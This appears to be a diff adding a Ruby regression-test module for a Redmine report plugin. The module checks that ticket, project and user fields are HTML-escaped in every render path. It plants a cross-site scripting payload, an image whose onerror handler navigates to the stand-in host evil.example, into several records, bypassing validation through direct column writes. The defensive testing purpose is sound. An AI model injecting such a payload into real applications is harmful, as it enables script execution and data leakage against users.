@@ -38,3 +38,39 @@ ensure
   ReporterProjectTab.send(:remove_const, :MAX_SETTINGS_BYTES)
   ReporterProjectTab.const_set(:MAX_SETTINGS_BYTES, previous)
 end
+
+# ESCAPE BY DEFAULT (2026-12-12). One payload per path, the coordinator's measured one: an
+# image whose `onerror` navigates the frame to an outside host. Every render path has a test
+# that puts it in ticket data, renders through that path, and asserts the document that
+# reaches the reader (the frame's `srcdoc`, the HTML a PDF engine is handed) carries it as
+# text. RED on a96e0a8, where each of them found the element verbatim.
+module EscapeByDefaultPayload
+  PAYLOAD = %(<img src=x onerror="location='http://evil.example/?d='+1">)
+  ESCAPED = ERB::Util.html_escape(PAYLOAD).to_str
+  # Prints every field the defect names: subject, description, the last note, a custom field
+  # value, the project name and the author name, from the scope the report receives.
+  TEMPLATE = '{% for issue in issues %}<p class="s">{{ issue.subject }}</p>' \
+             '<p class="d">{{ issue.description }}</p>' \
+             '{% for j in issue.journals.all %}<p class="n">{{ j.notes }}</p>{% endfor %}' \
+             '<p class="p">{{ issue.project.name }}</p><p class="a">{{ issue.author.name }}</p>' \
+             '{% endfor %}<p class="t">{{ project.name }}</p>'
+
+  # Writes the payload into issue 1's subject, description and a note, project 1's name and
+  # jsmith's last name. Columns, not `save!`: Redmine validates a project name's length and
+  # this is about what reaches the document, not about what the form accepts.
+  def plant_escape_payload
+    issue = Issue.find(1)
+    issue.update_columns(subject: PAYLOAD, description: PAYLOAD)
+    Journal.create!(journalized: issue, user: User.find(2), notes: PAYLOAD)
+    Project.find(1).update_column(:name, PAYLOAD)
+    User.find(2).update_column(:lastname, PAYLOAD)
+  end
+
+  # The document as the reader's browser parses it: Rails escapes the `srcdoc` attribute once,
+  # Nokogiri undoes exactly that, and what is left is the report's own HTML.
+  def assert_payload_is_text(document, where)
+    assert_includes document, ESCAPED, "#{where}: the payload must be printed, as text"
+    refute_includes document, '<img src=x', "#{where}: the payload became an element"
+    refute_includes document, 'onerror="location', "#{where}: the handler reached the markup"
+  end
+end
